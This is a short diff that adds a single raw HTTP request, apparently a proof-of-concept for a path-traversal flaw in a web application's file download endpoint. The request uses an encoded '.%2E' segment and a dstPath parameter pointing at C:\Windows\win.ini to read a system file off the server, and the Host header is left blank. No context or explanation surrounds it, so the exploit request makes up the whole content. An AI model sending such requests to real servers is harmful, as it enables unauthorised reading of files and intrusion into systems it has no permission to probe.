@@ -1,0 +1,2 @@
+GET /trwfe/service/.%2E/file/downFileByconfirm.do?dstPath=C:\Windows\win.ini&fileName=&processInstanceIds= HTTP/1.1
+Host:
